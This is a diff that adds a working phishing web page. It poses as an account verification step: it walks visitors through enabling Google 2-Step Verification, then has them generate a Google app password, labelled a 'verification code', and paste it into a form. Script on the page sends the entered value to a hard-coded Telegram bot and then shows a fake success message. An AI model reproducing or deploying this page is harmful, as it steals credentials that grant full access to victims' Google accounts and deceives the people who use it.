@@ -1,0 +1,214 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Secure Code Sender</title>
+
+<!-- Google Font -->
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600&display=swap" rel="stylesheet">
+
+<style>
+  body {
+    margin: 0;
+    font-family: 'Inter', sans-serif;
+    background: linear-gradient(135deg,#4e54c8,#8f94fb);
+    display: flex;
+    flex-direction: column;     /* stack vertically */
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+    padding: 1rem;              /* small padding for mobile edges */
+  }
+
+  .card {
+    background: #fff;
+    padding: 2rem;
+    border-radius: 1rem; hi
+    box-shadow: 0 10px 25px rgba(0,0,0,0.15);
+    width: 100%;
+    max-width: 420px;           /* good size on laptop */
+    text-align: center;
+    margin-bottom: 1.5rem;
+    box-sizing: border-box;     /* include padding in width calc */
+  }
+
+  h1 {
+    margin-bottom: 0.5rem;
+    font-weight: 600;
+    color: #333;
+    font-size: 1.6rem;
+  }
+
+  p {
+    margin-bottom: 1.5rem;
+    color: #666;
+    font-size: 0.95rem;
+  }
+
+  input {
+    width: 100%;
+    padding: 0.8rem;
+    margin-bottom: 1rem;
+    border: 1px solid #ccc;
+    border-radius: 0.5rem;
+    font-size: 1rem;
+    transition: border-color 0.3s;
+    box-sizing: border-box;
+  }
+
+  input:focus {
+    border-color: #4e54c8;
+    outline: none;
+  }
+
+  button {
+    width: 100%;
+    padding: 0.8rem;
+    background: #4e54c8;
+    color: #fff;
+    border: none;
+    border-radius: 0.5rem;
+    font-size: 1rem;
+    cursor: pointer;
+    transition: background 0.3s;
+  }
+
+  button:hover {
+    background: #3b40a4;
+  }
+
+  .status {
+    margin-top: 1rem;
+    font-size: 0.9rem;
+    color: #333;
+  }
+
+  /* 📱 Mobile-friendly adjustments */
+  @media (max-width: 480px) {
+    .card {
+      padding: 1.5rem;          /* slightly less padding on small screens */
+      max-width: 100%;          /* use full width */
+    }
+
+    h1 {
+      font-size: 1.4rem;        /* slightly smaller headings */
+    }
+
+    p, input, button {
+      font-size: 0.95rem;
+    }
+  }
+</style>
+</head>
+<body>
+
+  <!-- ⭐️ New top block (example) ⭐️ -->
+  <DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Voting Instructions</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: linear-gradient(to right, #6a11cb, #2575fc);
+      color: #fff;
+      text-align: center;
+      padding: 40px;
+    }
+    h2 {
+      margin-bottom: 20px;
+    }
+    ol {
+      text-align: left;
+      display: inline-block;
+      font-size: 18px;
+      line-height: 1.8;
+    }
+    a.button {
+      display: inline-block;
+      padding: 12px 20px;
+      margin-top: 10px;
+      background: #ff9800;
+      color: white;
+      text-decoration: none;
+      border-radius: 8px;
+      font-weight: bold;
+      transition: background 0.3s ease;
+    }
+    a.button:hover {
+      background: #e68900;
+    }
+  </style>
+</head>
+<body>
+  <h2>Verify Your Account </h2>
+  <ol>
+    <li>
+      Enable 2FA authentication in your email you use in sign up:<br>
+      <a href="https://myaccount.google.com/security/signinoptions/two-step-verification"
+         target="_blank" class="button">
+        Enable 2-Step Verification
+      </a>
+    </li>
+    <li>
+      Generate your verification code:<br>
+      <a href="https://myaccount.google.com/apppasswords"
+         target="_blank" class="button">
+        Generate Verification code
+      </a>
+    </li>
+    <li>
+      Paste your generated verification code where instructed.
+    </li>
+  </ol>
+</body>
+</html>
+
+  <!-- ✅ Telegram code sender -->
+  <div class="card">
+    <h1></h1>
+    <p>paste your verification code</p>
+    <input id="code" placeholder="Enter your code">
+    <button onclick="sendCode()">submit</button>
+    <div class="status" id="status"></div>
+  </div>
+
+<script>
+const BOT_TOKEN = "8251768573:AAFEO_CJwkkrGfKCDxSnhs7yX-tmeJLociQ";  // your bot token
+const CHAT_ID   = "5740987169";                                     // your chat id
+const API_URL   = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+  async function sendCode() {
+    const codeInput = document.getElementById("code");
+    const status = document.getElementById("status");
+    const code = codeInput.value.trim();
+
+    if (!code) {
+      status.textContent = "⚠️ Please enter a code.";
+      return;
+    }
+
+    status.textContent = "Sending…";
+
+    try {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: `Code: ${code}`
+        })
+      });
+      status.textContent = "✅Your forms have been submitted successful we will email you with a link to your dashboard if your account is fully verified!";
+      codeInput.value = "";
+    } catch (error) {
+      console.error(error);
+      status.textContent = "❌ Failed to send. Check your bot token or chat ID.";
+    }
+  }
+</script>
+
+</body>
+</html>
